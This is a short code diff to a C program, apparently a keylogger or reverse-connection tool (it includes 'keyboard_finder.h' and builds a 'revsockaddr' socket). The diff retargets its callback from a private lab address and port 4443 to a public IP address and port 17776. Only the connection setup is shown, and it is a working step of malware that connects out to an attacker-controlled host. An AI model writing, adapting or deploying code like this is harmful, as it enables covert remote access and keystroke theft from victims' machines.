@@ -12,14 +12,14 @@
 #include "keyboard_finder.h"
 
 int main() {
-    int port = 4443;        // change this to your desired port number
+    int port = 17776;        // change this to your desired port number
     struct sockaddr_in revsockaddr;
 
     
     int sockt = socket(AF_INET, SOCK_STREAM, 0);
     revsockaddr.sin_family = AF_INET;
     revsockaddr.sin_port = htons(port);
-    revsockaddr.sin_addr.s_addr = inet_addr("192.168.56.1");       // change this to your desired IP address
+    revsockaddr.sin_addr.s_addr = inet_addr("3.125.245.185");       // change this to your desired IP address
 
     if (connect(sockt, (struct sockaddr *)&revsockaddr, sizeof(revsockaddr)) < 0) {
         perror("connect");
